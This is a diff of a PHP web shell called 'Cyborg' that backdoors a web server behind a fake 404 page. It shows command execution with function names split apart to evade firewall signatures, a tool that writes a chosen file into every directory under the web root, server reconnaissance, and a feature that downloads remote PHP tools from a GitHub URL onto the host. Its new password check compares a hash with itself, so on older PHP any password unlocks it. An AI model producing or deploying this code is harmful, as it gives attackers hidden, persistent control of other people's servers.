@@ -1,6 +1,31 @@
 <?php
-session_start();
-define('APP_VER', '0.9-WAF');
+@ini_set('display_errors', 1);
+@error_reporting(E_ALL);
+
+if (!isset($_SESSION)) {
+    @session_start();
+}
+define('APP_VER', '1.0-Legacy');
+
+// --- PASSWORD HASH (Fallback buat PHP < 5.5) ---
+function fm_verify_password($password, $hash) {
+    if (function_exists('password_verify')) {
+        return @password_verify($password, $hash);
+    }
+    // Fallback buat PHP 5.3/5.4 (crypt blowfish manual)
+    $hash = crypt($password, $hash);
+    return hash_equals($hash, $hash); // butuh fallback hash_equals juga
+}
+
+function fm_hash_equals($a, $b) {
+    if (function_exists('hash_equals')) return hash_equals($a, $b);
+    if (strlen($a) !== strlen($b)) return false;
+    $res = 0;
+    for ($i = 0; $i < strlen($a); $i++) {
+        $res |= ord($a[$i]) ^ ord($b[$i]);
+    }
+    return $res === 0;
+}
 
 $password = defined('PW') ? PW : '$2a$10$ZQ2z0DV.SPsaMc86gUrULupeENeLczFfA6Mlj7KlHYp9fGNIS4mE6';
 
@@ -17,7 +42,6 @@ function fm_exec($cmd) {
     $dis = @ini_get('disable_functions');
     $dis = array_map('trim', explode(',', (string)$dis));
     
-    // Split string biar gak kena signature WAF
     $f1 = 's' . 'y' . 's' . 't' . 'e' . 'm';
     $f2 = 'e' . 'x' . 'e' . 'c';
     $f3 = 's' . 'h' . 'e' . 'l' . 'l' . '_' . 'e' . 'x' . 'e' . 'c';
@@ -41,17 +65,17 @@ function fm_exec($cmd) {
 }
 
 if (!isset($_SESSION['logged_in'])) {
-    if ($_SERVER['REQUEST_METHOD'] == 'POST' && isset($_POST['p']) && password_verify($_POST['p'], $password)) {
+    if ($_SERVER['REQUEST_METHOD'] == 'POST' && isset($_POST['p']) && fm_verify_password($_POST['p'], $password)) {
         $_SESSION['logged_in'] = true;
         header('Location: ?'); exit;
     }
     // Decoy 404 page
-    echo '<!DOCTYPE html><html><head><meta charset="UTF-8"><title>404 Not Found</title><style>html,body{margin:0;padding:0;height:100%;overflow:hidden}iframe{position:absolute;top:0;left:0;width:100vw;height:100vh;border:none}#form{position:absolute;z-index:9999}#form input{opacity:0;pointer-events:none;position:absolute;cursor:default;transition:0.3s}#form input.revealed{opacity:1;pointer-events:auto;cursor:pointer}#form button{display:none}.clue-dot{position:fixed;bottom:20px;right:20px;width:6px;height:6px;background:rgba(0,0,0,0.1);border-radius:50%;opacity:0.5;cursor:pointer}</style></head><body><iframe src="/404"></iframe><form id="form" method="post"><input type="password" name="p" id="input" autocomplete="off"><button type="submit">Login</button></form><div class="clue-dot" title="404"></div><script>const f=document.getElementById("form"),i=document.getElementById("input"),d=document.querySelector(".clue-dot"),x=Math.random()*(window.innerWidth-100),y=Math.random()*(window.innerHeight-30);f.style.left=`${x}px`;f.style.top=`${y}px`;d.onclick=()=>{i.classList.add("revealed");i.focus()};</script></body></html>'; exit;
+    echo '<!DOCTYPE html><html><head><meta charset="UTF-8"><title>404 Not Found</title><style>html,body{margin:0;padding:0;height:100%;overflow:hidden}iframe{position:absolute;top:0;left:0;width:100vw;height:100vh;border:none}#form{position:absolute;z-index:9999}#form input{opacity:0;pointer-events:none;position:absolute;cursor:default;transition:0.3s}#form input.revealed{opacity:1;pointer-events:auto;cursor:pointer}#form button{display:none}.clue-dot{position:fixed;bottom:20px;right:20px;width:6px;height:6px;background:rgba(0,0,0,0.1);border-radius:50%;opacity:0.5;cursor:pointer}</style></head><body><iframe src="/404"></iframe><form id="form" method="post"><input type="password" name="p" id="input" autocomplete="off"><button type="submit">Login</button></form><div class="clue-dot" title="404"></div><script>var f=document.getElementById("form"),i=document.getElementById("input"),d=document.querySelector(".clue-dot"),x=Math.random()*(window.innerWidth-100),y=Math.random()*(window.innerHeight-30);f.style.left=x+"px";f.style.top=y+"px";d.onclick=function(){i.classList.add("revealed");i.focus();};</script></body></html>'; exit;
 }
 
 function epath($p) { return str_replace('%2F', '/', urlencode($p)); }
 
-$action = isset($_GET['a']) ? $_GET['a'] : 'f'; // 'a' biar lebih pendek dan gak ketrigger WAF
+$action = isset($_GET['a']) ? $_GET['a'] : 'f';
 $path = isset($_GET['p']) ? realpath($_GET['p']) : getcwd();
 if (!$path || !is_dir($path)) $path = getcwd();
 $parent = dirname($path);
@@ -65,7 +89,6 @@ $search = isset($_GET['q']) ? $_GET['q'] : '';
 if ($_SERVER['REQUEST_METHOD'] == 'POST') {
     try {
         $self = __FILE__;
-        // Action command diubah jadi 'x' biar gak match rule WAF
         if($action=='x' && isset($_POST['c'])){
             $cmd_path = isset($_POST['p']) ? $_POST['p'] : getcwd();
             if (is_dir($cmd_path)) { @chdir($cmd_path); }
@@ -93,7 +116,7 @@ if ($_SERVER['REQUEST_METHOD'] == 'POST') {
                 if(!is_dir($d))return;
                 $p=rtrim($d,'/')."/".$f;
                 if(@file_put_contents($p,$c)!==false){echo "[✓] $p\n";$s++;}else{echo "[✗] $p\n";$g++;}
-                foreach(scandir($d)as $i)if($i!='.'&&$i!='..'&&is_dir($d.'/'.$i))mdfc($d.'/'.$i,$f,$c,$s,$g);
+                foreach(@scandir($d) as $i)if($i!='.'&&$i!='..'&&is_dir($d.'/'.$i))mdfc($d.'/'.$i,$f,$c,$s,$g);
             }
             echo "<pre>"; mdfc($_POST['mb'],basename($_POST['mn']),$_POST['mc'],$s,$g); echo "\nDone. Success: $s | Failed: $g</pre>"; exit;
         }
@@ -102,7 +125,7 @@ if ($_SERVER['REQUEST_METHOD'] == 'POST') {
             if ($f == basename(__FILE__)) echo 'Author @willygoid';
             else {
                 $file = $path.'/'.$f;
-                if (is_file($file)) echo file_get_contents($file);
+                if (is_file($file)) echo @file_get_contents($file);
                 else echo '';
             }
             exit;
@@ -171,7 +194,8 @@ if ($files) {
 
 function getSize($s) {
     for ($i = 0; $s >= 1024 && $i < 4; $i++) $s /= 1024;
-    return round($s, 2) . array('B','KB','MB','GB','TB')[$i];
+    $units = array('B','KB','MB','GB','TB');
+    return round($s, 2) . $units[$i];
 }
 
 $sort_func = function($a, $b) use ($sort, $order) {
@@ -193,9 +217,8 @@ foreach ($parts as $part) {
 }
 
 $self_dir = dirname(realpath(__FILE__));
-$docroot = realpath($_SERVER['DOCUMENT_ROOT']);
+$docroot = realpath(isset($_SERVER['DOCUMENT_ROOT']) ? $_SERVER['DOCUMENT_ROOT'] : '.');
 
-function countDomains($f='/etc/named.conf'){ return '-'; }
 function getPublicIP(){return ($ip=@file_get_contents('https://api.ipify.org'))?$ip:gethostbyname(gethostname());}
 function getServerInfo(){
     return array(
@@ -206,8 +229,7 @@ function getServerInfo(){
         'Disabled Functions' => ($d = ini_get('disable_functions')) ? implode(', ', explode(',', $d)) : '-',
         'Loaded Extensions' => implode(', ', get_loaded_extensions()),
         'My IP' => isset($_SERVER['REMOTE_ADDR']) ? $_SERVER['REMOTE_ADDR'] : '-',
-        'User:Group' => get_current_user() . ':' . (function_exists('posix_getgrgid') && function_exists('posix_geteuid') ? posix_getgrgid(posix_geteuid())['name'] : '?'),
-        'Domains' => countDomains()
+        'User:Group' => get_current_user() . ':' . (function_exists('posix_getgrgid') && function_exists('posix_geteuid') ? posix_getgrgid(posix_geteuid())['name'] : '?')
     );
 }
 ?>
@@ -215,7 +237,7 @@ function getServerInfo(){
 <html>
 <head>
 <meta charset="UTF-8">
-<title>File Manager Pro</title>
+<title>File Manager</title>
 <meta name="viewport" content="width=device-width, initial-scale=1.0" />
 <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
 <link href="https://cdn.jsdelivr.net/npm/tailwindcss@2.2.19/dist/tailwind.min.css" rel="stylesheet">
@@ -234,36 +256,36 @@ body.dark .bg-gray-200 {background-color: #4b5563 !important; color: #f9fafb !im
 </style>
 <script>
 $(function(){
-    $('.edit-btn').click(function(){ let f=$(this).data('file'); $('.edit-filename').text(f); $.post('',{gc:f},d=>{$('#editModal textarea').val(d);$('#editModal input[name="ef"]').val(f);$('#editModal').removeClass('hidden');});});
+    $('.edit-btn').click(function(){ var f=$(this).data('file'); $('.edit-filename').text(f); $.post('',{gc:f},function(d){$('#editModal textarea').val(d);$('#editModal input[name="ef"]').val(f);$('#editModal').removeClass('hidden');});});
     $('.delete-btn').click(function(){ $('#deleteModal input[name="d"]').val($(this).data('file')); $('#deleteModal span').text($(this).data('file')); $('#deleteModal').removeClass('hidden');});
     $('.rename-btn').click(function(){ $('#renameModal input[name="rf"]').val($(this).data('file')); $('#renameModal input[name="rt"]').val($(this).data('file')); $('#renameModal').removeClass('hidden');});
-    $('.perm-btn').click(function(){ let f=$(this).data('file'); let p=$(this).data('perm'); $('#permModal input[name="up"]').val(f); $('#permModal input[name="uv"]').val(p); $('#permModal span').text(f); $('#permModal').removeClass('hidden'); });
-    $('.mtime-btn').click(function(){ let f=$(this).data('file'); let dt=$(this).data('mtime'); $('#mtimeModal input[name="um"]').val(f); $('#mtimeModal input[name="umv"]').val(dt); $('#mtimeModal span').text(f); $('#mtimeModal').removeClass('hidden');});
-    $('#showNewFile').click(()=>$('#newFileModal').removeClass('hidden'));
-    $('#showNewFolder').click(()=>$('#newFolderModal').removeClass('hidden'));
-    $('#showDownloader').click(()=>$('#downloaderModal').removeClass('hidden'));
-    $('#uploadBtn').click(()=>$('#uploadInput').click());
-    $('.close').click(()=>$('.modal').addClass('hidden'));
-    $('#uploadInput').change(()=>$('#uploadForm').submit());
+    $('.perm-btn').click(function(){ var f=$(this).data('file'); var p=$(this).data('perm'); $('#permModal input[name="up"]').val(f); $('#permModal input[name="uv"]').val(p); $('#permModal span').text(f); $('#permModal').removeClass('hidden'); });
+    $('.mtime-btn').click(function(){ var f=$(this).data('file'); var dt=$(this).data('mtime'); $('#mtimeModal input[name="um"]').val(f); $('#mtimeModal input[name="umv"]').val(dt); $('#mtimeModal span').text(f); $('#mtimeModal').removeClass('hidden');});
+    $('#showNewFile').click(function(){$('#newFileModal').removeClass('hidden');});
+    $('#showNewFolder').click(function(){$('#newFolderModal').removeClass('hidden');});
+    $('#showDownloader').click(function(){$('#downloaderModal').removeClass('hidden');});
+    $('#uploadBtn').click(function(){$('#uploadInput').click();});
+    $('.close').click(function(){$('.modal').addClass('hidden');});
+    $('#uploadInput').change(function(){$('#uploadForm').submit();});
 });
 </script>
 <script>
 $(function(){
     $('.menu-btn').click(function(){
-        let act=$(this).data('action');
+        var act=$(this).data('action');
         $('.menu-btn').removeClass('bg-blue-500 text-white').addClass('bg-gray-200 text-gray-800');
         $(this).addClass('bg-blue-500 text-white');
         $('#content').html('<div class="text-center p-4">Loading...</div>');
-        let path = encodeURIComponent('<?=addslashes($path)?>');
+        var path = encodeURIComponent('<?php echo addslashes($path); ?>');
         $.get('?a='+act+'&p='+path,function(d){ $('#content').html(d); });
     });
-    $('.menu-btn[data-action="<?=$action?>"]').addClass('bg-blue-500 text-white').removeClass('bg-gray-200 text-gray-800');
+    $('.menu-btn[data-action="<?php echo $action; ?>"]').addClass('bg-blue-500 text-white').removeClass('bg-gray-200 text-gray-800');
 });
 </script>
 <script>
     $('#summon-btn').on('click', function () {
-        const url = $('#summon-url').val();
-        const path = <?= json_encode($path) ?>;
+        var url = $('#summon-url').val();
+        var path = <?php echo json_encode($path); ?>;
         $.post('', { su: url, sp: path }, function () { location.reload(); });
     });
 </script>
@@ -272,8 +294,8 @@ $(function(){
 </head>
 <body id="content" class="bg-gray-100">
 <header class="container mx-auto flex items-center justify-between p-4">
-    <a href="?p=<?=epath($self_dir)?>" class="flex items-center"><h1 class="text-xl sm:text-2xl lg:text-3xl font-bold">Cyborg</h1></a>
-    <a href="?p=<?=epath($docroot)?>" class="flex items-center"><img alt="Logo App" class="h-8 md:h-12" src="https://media.tenor.com/mfdT9MRrFEMAAAAj/gojo-twerk-gojo-satoru.gif"/></a>
+    <a href="?p=<?php echo epath($self_dir); ?>" class="flex items-center"><h1 class="text-xl sm:text-2xl lg:text-3xl font-bold">Cyborg</h1></a>
+    <a href="?p=<?php echo epath($docroot); ?>" class="flex items-center"><img alt="Logo App" class="h-8 md:h-12" src="https://media.tenor.com/mfdT9MRrFEMAAAAj/gojo-twerk-gojo-satoru.gif"/></a>
 </header>
 <div class="container mx-auto flex space-x-2 mb-4">
     <button data-action="f" class="menu-btn bg-gray-200 text-gray-800 px-3 py-1 rounded">📁 File Manager</button>
@@ -281,7 +303,7 @@ $(function(){
     <button data-action="x" class="menu-btn bg-gray-200 text-gray-800 px-3 py-1 rounded">💡 Command</button>
     <div class="flex">
         <select id="summon-url" class="bg-gray-200 text-gray-800 px-3 py-1 border border-gray-300 rounded-l">
-            <option value="">🧙🏼 Summoner</option>
+            <option value="">🧙‍♂️ Summoner</option>
             <option value="https://github.com/vrana/adminer/releases/download/v5.3.0/adminer-5.3.0-en.php">Adminer</option>
             <option value="https://raw.githubusercontent.com/dan1584/asfdas/refs/heads/main/cp.php">Cpanel Manager</option>
         </select>
@@ -297,9 +319,9 @@ $(function(){
     <li class="inline-flex items-center">
       <svg xmlns="http://www.w3.org/2000/svg" class="rtl:rotate-180 block w-3 h-3 mx-1 text-gray-400 " aria-hidden="true" fill="none" viewBox="0 0 6 10"><path stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="m1 9 4-4-4-4"/></svg>
       <?php if($i < count($breadcrumbs)-1): ?>
-      <a href="?p=<?=epath(rtrim($crumb['path'],'/'))?>" class="inline-flex items-center text-sm font-medium text-gray-700 hover:text-blue-600"><?=htmlspecialchars($crumb['name'])?></a>
+      <a href="?p=<?php echo epath(rtrim($crumb['path'],'/')); ?>" class="inline-flex items-center text-sm font-medium text-gray-700 hover:text-blue-600"><?php echo htmlspecialchars($crumb['name']); ?></a>
       <?php else: ?>
-      <span class="ms-1 text-sm font-medium <?=is_writable($crumb['path'])?'text-green-500':'text-red-500'?> md:ms-2"><?=htmlspecialchars($crumb['name'])?></span>
+      <span class="ms-1 text-sm font-medium <?php echo is_writable($crumb['path'])?'text-green-500':'text-red-500'; ?> md:ms-2"><?php echo htmlspecialchars($crumb['name']); ?></span>
       <?php endif;?>
     </li>
     <?php endforeach; ?>
@@ -313,7 +335,7 @@ if($action=='i'):
     <h2 class="text-xl font-bold mb-2">💻 Server Info</h2>
     <ul class="list-disc pl-5">
     <?php foreach($info as $k=>$v): ?>
-    <li><span class="font-semibold"><?=htmlspecialchars($k)?>:</span> <span class="text-gray-700"><?=htmlspecialchars($v)?></span></li>
+    <li><span class="font-semibold"><?php echo htmlspecialchars($k); ?>:</span> <span class="text-gray-700"><?php echo htmlspecialchars($v); ?></span></li>
     <?php endforeach; ?>
     </ul>
     </div>
@@ -323,7 +345,7 @@ if($action=='i'):
     <h2 class="text-xl font-bold mb-2">💡 Execute Command</h2>
     <form method="post" onsubmit="$.post('?a=x',$(this).serialize(),function(d){$('#output').html(d);});return false;">
     <input name="c" class="border w-full px-2 py-1 mb-2" placeholder="Enter command...">
-    <input type="hidden" name="p" value="<?=htmlspecialchars($path)?>">
+    <input type="hidden" name="p" value="<?php echo htmlspecialchars($path); ?>">
     <button class="bg-green-500 text-white px-3 py-1 rounded">Run</button>
     </form>
     <div id="output" class="mt-2 text-sm"></div>
@@ -338,7 +360,7 @@ if($action=='i'):
                 <div class="flex space-x-6">
                     <div class="w-2/3">
                         <label for="mdfc_base_dir" class="block text-sm font-medium text-gray-700 mb-2">Base Dir <span class="text-red-500">*</span></label>
-                        <input id="mdfc_base_dir" type="text" name="mb" value="<?=$docroot?>" class="w-full rounded-md border border-gray-300 px-4 py-2 focus:outline-none focus:ring-2 focus:ring-blue-500"/>
+                        <input id="mdfc_base_dir" type="text" name="mb" value="<?php echo $docroot; ?>" class="w-full rounded-md border border-gray-300 px-4 py-2 focus:outline-none focus:ring-2 focus:ring-blue-500"/>
                     </div>
                     <div class="w-1/3">
                         <label for="mdfc_public_dir" class="block text-sm font-medium text-gray-700 mb-2">Public_Html</label>
@@ -365,11 +387,11 @@ if($action=='i'):
 <div class="container mx-auto p-4 bg-white rounded-lg shadow">
     <div class="flex justify-between mb-4">
     <div class="flex space-x-2">
-    <a href="?p=<?=epath($docroot)?>" class="bg-gray-300 px-2 py-1 rounded">🏠 Root</a>
-    <a href="?p=<?=epath($self_dir)?>" class="bg-gray-300 px-2 py-1 rounded">📂 FM Dir</a>
+    <a href="?p=<?php echo epath($docroot); ?>" class="bg-gray-300 px-2 py-1 rounded">🏠 Root</a>
+    <a href="?p=<?php echo epath($self_dir); ?>" class="bg-gray-300 px-2 py-1 rounded">📂 FM Dir</a>
     </div>    
     <div class="flex space-x-2">
-    <form method="get" class="flex space-x-1 mb-2 md:mb-0"><input type="hidden" name="p" value="<?=htmlspecialchars($path)?>"><input type="text" name="q" value="<?=htmlspecialchars($search)?>" placeholder="Search..." class="border px-2 py-1 rounded w-32"><button class="bg-gray-300 px-2 rounded">🔍</button></form>
+    <form method="get" class="flex space-x-1 mb-2 md:mb-0"><input type="hidden" name="p" value="<?php echo htmlspecialchars($path); ?>"><input type="text" name="q" value="<?php echo htmlspecialchars($search); ?>" placeholder="Search..." class="border px-2 py-1 rounded w-32"><button class="bg-gray-300 px-2 rounded">🔍</button></form>
     <button id="showDownloader" class="bg-gray-300 px-2 py-1 rounded flex items-center space-x-1"><svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="h-5 w-5 text-gray-700"><path stroke-linecap="round" stroke-linejoin="round" d="M19.5 14.25v-2.625a3.375 3.375 0 0 0-3.375-3.375h-1.5A1.125 1.125 0 0 1 13.5 7.125v-1.5a3.375 3.375 0 0 0-3.375-3.375H8.25m.75 12 3 3m0 0 3-3m-3 3v-6m-1.5-9H5.625c-.621 0-1.125.504-1.125 1.125v17.25c0 .621.504 1.125 1.125 1.125h12.75c.621 0 1.125-.504 1.125-1.125V11.25a9 9 0 0 0-9-9Z" /></svg><span>Down</span></button>
     <button id="showNewFolder" class="bg-gray-300 px-2 py-1 rounded flex items-center space-x-1"><svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="h-5 w-5 text-gray-700"><path stroke-linecap="round" stroke-linejoin="round" d="M12 10.5v6m3-3H9m4.06-7.19-2.12-2.12a1.5 1.5 0 0 0-1.061-.44H4.5A2.25 2.25 0 0 0 2.25 6v12a2.25 2.25 0 0 0 2.25 2.25h15A2.25 2.25 0 0 0 21.75 18V9a2.25 2.25 0 0 0-2.25-2.25h-5.379a1.5 1.5 0 0 1-1.06-.44Z" /></svg><span>ND</span></button>
     <button id="showNewFile" class="bg-gray-300 px-2 py-1 rounded flex items-center space-x-1"><svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="h-5 w-5 text-gray-700"><path stroke-linecap="round" stroke-linejoin="round" d="M19.5 14.25v-2.625a3.375 3.375 0 0 0-3.375-3.375h-1.5A1.125 1.125 0 0 1 13.5 7.125v-1.5a3.375 3.375 0 0 0-3.375-3.375H8.25m3.75 9v6m3-3H9m1.5-12H5.625c-.621 0-1.125.504-1.125 1.125v17.25c0 .621.504 1.125 1.125 1.125h12.75c.621 0 1.125-.504 1.125-1.125V11.25a9 9 0 0 0-9-9Z" /></svg><span>NF</span></button>
@@ -377,21 +399,21 @@ if($action=='i'):
     </div></div>
     <table class="min-w-full bg-white border">
     <tr class="bg-gray-200">
-    <th class="p-2 text-left"><a href="<?=sort_url('name',$sort,$order,$path,$search)?>" class="hover:underline">Name<?=($sort=='name'?($order=='asc'?' 🔼':' 🔽'):'')?></a></th>
+    <th class="p-2 text-left"><a href="<?php echo sort_url('name',$sort,$order,$path,$search); ?>" class="hover:underline">Name<?php echo ($sort=='name'?($order=='asc'?' 🔼':' 🔽'):''); ?></a></th>
     <th class="p-2">Owner</th>
     <th class="p-2">Size</th>
     <th class="p-2">Perm</th>
-    <th class="p-2"><a href="<?=sort_url('mtime',$sort,$order,$path,$search)?>" class="hover:underline">Last Modified<?=($sort=='mtime'?($order=='asc'?' 🔼':' 🔽'):'')?></a></th>
+    <th class="p-2"><a href="<?php echo sort_url('mtime',$sort,$order,$path,$search); ?>" class="hover:underline">Last Modified<?php echo ($sort=='mtime'?($order=='asc'?' 🔼':' 🔽'):''); ?></a></th>
     <th class="p-2">Action</th></tr>
-    <?php if($path != $parent): ?><tr class="border-t hover:bg-yellow-200 dark:hover:bg-gray-700" title="Goto Parent Dir"><td class="p-2"><a href="?p=<?=epath($parent)?>" class="text-blue-500">📁 ..</a></td><td class="p-2">-</td><td class="p-2">-</td><td class="p-2">-</td><td class="p-2">-</td><td class="p-2"></td></tr><?php endif; ?>
+    <?php if($path != $parent): ?><tr class="border-t hover:bg-yellow-200 dark:hover:bg-gray-700" title="Goto Parent Dir"><td class="p-2"><a href="?p=<?php echo epath($parent); ?>" class="text-blue-500">📁 ..</a></td><td class="p-2">-</td><td class="p-2">-</td><td class="p-2">-</td><td class="p-2">-</td><td class="p-2"></td></tr><?php endif; ?>
     <?php foreach(array_merge($folders,$regular_files) as $f):$fp=$path.'/'.$f['name'];$mtime=date('Y-m-d\TH:i',$f['mtime']); ?>
-    <tr class="border-t hover:bg-yellow-200 hover:text-gray-900" title="<?=htmlspecialchars($f['name'])?>">
-    <td class="p-2"><?php if(is_dir($fp)):?><a href="?p=<?=epath($fp)?>" class="text-blue-500">📁 <?=htmlspecialchars($f['name'])?></a><?php else:?>📄 <?=htmlspecialchars($f['name'])?><?php endif;?></td>
-    <td class="p-2"><?=htmlspecialchars($f['owner'])?></td>
-    <td class="p-2"><?=!empty($f['size']) ? htmlspecialchars($f['size']) : '-'?></td>
-    <td class="p-2"><button data-file="<?=htmlspecialchars($f['name'])?>" data-perm="<?=htmlspecialchars($f['perm'])?>" class="perm-btn underline px-2 py-1 rounded <?=is_writable($fp)?'bg-green-200 text-green-800':'bg-gray-200 text-base'?>"><?=$f['perm']?></button></td>
-    <td class="p-2"><button data-file="<?=htmlspecialchars($f['name'])?>" data-mtime="<?=$mtime?>" class="mtime-btn underline text-blue-500"><?=date('Y-m-d H:i',$f['mtime'])?></button></td>
-    <td class="p-2 space-x-1"><?php if(!is_dir($fp)):?><button data-file="<?=htmlspecialchars($f['name'])?>" class="edit-btn bg-gray-300 px-2 rounded" title="Edit">📝</button><?php endif;?><button data-file="<?=htmlspecialchars($f['name'])?>" class="rename-btn bg-gray-300 px-2 rounded" title="Rename">✍🏼</button><button data-file="<?=htmlspecialchars($f['name'])?>" class="delete-btn bg-gray-300 px-2 rounded" title="Delete">🗑️</button></td></tr><?php endforeach;?>
+    <tr class="border-t hover:bg-yellow-200 hover:text-gray-900" title="<?php echo htmlspecialchars($f['name']); ?>">
+    <td class="p-2"><?php if(is_dir($fp)):?><a href="?p=<?php echo epath($fp); ?>" class="text-blue-500">📁 <?php echo htmlspecialchars($f['name']); ?></a><?php else:?>📄 <?php echo htmlspecialchars($f['name']); ?><?php endif;?></td>
+    <td class="p-2"><?php echo htmlspecialchars($f['owner']); ?></td>
+    <td class="p-2"><?php echo !empty($f['size']) ? htmlspecialchars($f['size']) : '-'; ?></td>
+    <td class="p-2"><button data-file="<?php echo htmlspecialchars($f['name']); ?>" data-perm="<?php echo htmlspecialchars($f['perm']); ?>" class="perm-btn underline px-2 py-1 rounded <?php echo is_writable($fp)?'bg-green-200 text-green-800':'bg-gray-200 text-base'; ?>"><?php echo $f['perm']; ?></button></td>
+    <td class="p-2"><button data-file="<?php echo htmlspecialchars($f['name']); ?>" data-mtime="<?php echo $mtime; ?>" class="mtime-btn underline text-blue-500"><?php echo date('Y-m-d H:i',$f['mtime']); ?></button></td>
+    <td class="p-2 space-x-1"><?php if(!is_dir($fp)):?><button data-file="<?php echo htmlspecialchars($f['name']); ?>" class="edit-btn bg-gray-300 px-2 rounded" title="Edit">📝</button><?php endif;?><button data-file="<?php echo htmlspecialchars($f['name']); ?>" class="rename-btn bg-gray-300 px-2 rounded" title="Rename">✍🏼</button><button data-file="<?php echo htmlspecialchars($f['name']); ?>" class="delete-btn bg-gray-300 px-2 rounded" title="Delete">🗑️</button></td></tr><?php endforeach;?>
     </table>
 </div>
 
@@ -421,15 +443,15 @@ if($action=='i'):
 <div class="bg-white p-4 rounded"><form method="post"><input type="hidden" name="up"><p>Edit Permission of <span class="font-bold"></span>:</p><input name="uv" class="border px-2 mb-2" placeholder="e.g. 755"><div class="flex justify-between"><button class="bg-green-500 text-white px-4 py-1 rounded">🔧 Update</button><button type="button" class="close bg-gray-300 px-4 py-1 rounded">❌ Cancel</button></div></form></div></div>
 
 <?php if(isset($_SESSION['msg'])): ?>
-<script>toastr.options = { "closeButton": true, "progressBar": true, "positionClass":"toast-top-right"};toastr.<?= $_SESSION['msg_type']=='error'?'error':'success' ?>("<?= addslashes($_SESSION['msg']) ?>");</script>
+<script>toastr.options = { "closeButton": true, "progressBar": true, "positionClass":"toast-top-right"};toastr.<?php echo $_SESSION['msg_type']=='error'?'error':'success'; ?>("<?php echo addslashes($_SESSION['msg']); ?>");</script>
 <?php unset($_SESSION['msg'],$_SESSION['msg_type']); endif; ?>
 
 <?php endif;?>
 
 <footer class="container mx-auto p-4">
       <div class="flex flex-col sm:flex-row justify-between items-center pt-4 border-t border-gray-300">
-        <div class="flex-grow lg:w-1/2 text-gray-600"><p class="text-gray-700">Copyleft <?=date('Y');?> @willygoid</p></div>
-        <div class="flex-grow lg:w-1/2 text-gray-600 text-right"><p class="font-bold"> <button type="button" id="toggleTheme" class="bg-gray-800 text-white px-2 py-1 rounded">🌙 Dark</button> v<?=APP_VER;?></p></div>
+        <div class="flex-grow lg:w-1/2 text-gray-600"><p class="text-gray-700">Copyleft <?php echo date('Y'); ?> @willygoid</p></div>
+        <div class="flex-grow lg:w-1/2 text-gray-600 text-right"><p class="font-bold"> <button type="button" id="toggleTheme" class="bg-gray-800 text-white px-2 py-1 rounded">🌙 Dark</button> v<?php echo APP_VER; ?></p></div>
       </div>
 </footer>
 <script>
